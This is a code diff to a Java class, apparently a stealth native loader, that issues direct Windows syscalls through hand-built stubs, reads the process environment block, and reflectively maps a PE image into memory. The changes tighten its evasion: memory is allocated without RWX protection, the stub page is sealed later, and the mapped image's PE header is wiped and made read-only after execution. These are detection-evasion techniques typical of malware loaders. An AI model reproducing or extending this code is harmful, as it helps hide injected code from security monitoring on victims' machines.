@@ -2053,9 +2053,6 @@ public final class boot_AliceHotSpot
                 (byte) 0x65, (byte) 0x48, (byte) 0x8B, (byte) 0x04, (byte) 0x25, 0x60, 0, 0, 0, (byte) 0xC3
             });
 
-            // Seal stub page to RX (no permanent RWX page)
-            syscallProtect(rwxPage, 1L << 12, 0x20);
-
             ALLOC_METHOD = allocMethod;
             CALL_METHOD = callMethod;
             ALLOC_I2C_ENTRY = getInterpretedEntry(allocMethod);
@@ -2066,9 +2063,13 @@ public final class boot_AliceHotSpot
             markNoInlineAndNoJit(callMethod);
             markNoInlineAndNoJit(findMethod(Bootstrap.class, "invokeNative4", "(JJJJJ)J"));
             markNoInlineAndNoJit(findMethod(Bootstrap.class, "syscallAlloc", "(J)J"));
+            markNoInlineAndNoJit(findMethod(Bootstrap.class, "syscallAllocProt", "(JI)J"));
             markNoInlineAndNoJit(findMethod(Bootstrap.class, "syscallProtect", "(JJI)I"));
             markNoInlineAndNoJit(findMethod(Bootstrap.class, "getPeb", "()J"));
             markNoInlineAndNoJit(findMethod(boot_AliceHotSpot.class, "invokeNative", "(JJJJJ)J"));
+
+            // Seal stub page to RX (no permanent RWX page) after all entries are saved and marked.
+            syscallProtect(rwxPage, 1L << 12, 0x20);
         }
 
         private static final byte[] buildNtAllocStub(int ssn, long argsBuf)
@@ -2202,13 +2203,18 @@ public final class boot_AliceHotSpot
 
         private static final synchronized long syscallAlloc(long size)
         {
+            return syscallAllocProt(size, PAGE_EXECUTE_READWRITE);
+        }
+
+        private static final synchronized long syscallAllocProt(long size, int prot)
+        {
             ensureStubsBound();
             UNSAFE.putLong(CODE_ALLOC_PTR, 0L);
             UNSAFE.putLong(CODE_SIZE_PTR, size);
             UNSAFE.putLong(FN_ARGS_BUF, CODE_ALLOC_PTR);
             UNSAFE.putLong(FN_ARGS_BUF + 8L, CODE_SIZE_PTR);
             UNSAFE.putLong(FN_ARGS_BUF + 16L, MEM_COMMIT | MEM_RESERVE);
-            UNSAFE.putLong(FN_ARGS_BUF + 24L, PAGE_EXECUTE_READWRITE);
+            UNSAFE.putLong(FN_ARGS_BUF + 24L, prot & 0xFFFFFFFFL);
             return allocHolder();
         }
 
@@ -2613,7 +2619,7 @@ public final class boot_AliceHotSpot
         int sizeOfHeaders = u32(pe, optOff + 60);
         int entryRva = u32(pe, optOff + 16);
 
-        long base = allocateExecutable(sizeOfImage & 0xFFFFFFFFL);
+        long base = Bootstrap.syscallAllocProt(sizeOfImage & 0xFFFFFFFFL, 0x04); // PAGE_READWRITE (zero RWX from birth)
         if (base == 0) return false;
 
         // 1. Copy headers + sections
@@ -2743,6 +2749,8 @@ public final class boot_AliceHotSpot
             LAST_MAPPED_BASE = base;
             LAST_CTL_FN = ctlFn;
             invokeNative(ctlFn, 44L, base, 0L, 0L);
+            wipeMappedPeHeader();
+            protectMemory(base, sizeOfHeaders > 0 ? (sizeOfHeaders & 0xFFFFFFFFL) : 0x1000L, 0x02); // PAGE_READONLY
             return true;
         }
         return false;
